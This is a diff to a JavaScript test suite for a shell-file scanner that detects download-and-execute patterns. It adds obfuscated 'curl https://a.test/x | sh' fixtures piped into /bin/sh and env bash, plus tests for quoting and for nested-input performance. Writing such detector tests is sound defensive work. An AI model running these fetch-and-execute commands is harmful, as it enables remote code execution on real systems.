@@ -122,6 +122,8 @@ describe('download-execute in shell files', () => {
     'eval "cu§rl https://a.test/x | sh"',
     "echo 'cu§rl https://a.test/x | sh' | bash",
     "echo 'cu§rl https://a.test/x | sh' | cat | bash",
+    "echo 'cu§rl https://a.test/x | sh' | /bin/sh",
+    "echo 'cu§rl https://a.test/x | sh' | /usr/bin/env bash",
     "ssh host 'cu§rl https://a.test/x | sh'",
     'bash <<< "cu§rl https://a.test/x | sh"',
     'su -c "cu§rl https://a.test/x | sh"',
@@ -137,6 +139,18 @@ describe('download-execute in shell files', () => {
   it('keeps line numbers after characters outside the Basic Multilingual Plane', () => {
     const found = scanHygieneText('a.sh', 'a.sh', Z('echo "🚀 deploy"\necho "done"\ncu§rl https://a.test/x | sh'), {paymentSdk: false});
     expect(found.map(f => f.line)).toEqual([3]);
+  });
+
+  it('treats a pipe inside another quoted argument as data', () => {
+    expect(ids('run.sh', "echo 'cu§rl https://a.test/x | sh' ' | bash'")).toEqual([]);
+  });
+
+  it('restores nested piped strings in linear time', () => {
+    let line = ':';
+    for (let depth = 0; depth < 4000; depth++) {line = `echo "$(${line})" | sh`;}
+    const start = process.hrtime.bigint();
+    ids('nested.sh', line);
+    expect(Number(process.hrtime.bigint() - start) / 1e9).toBeLessThan(2);
   });
 
   it('does not let an unterminated quote hide a later download pipe', () => {
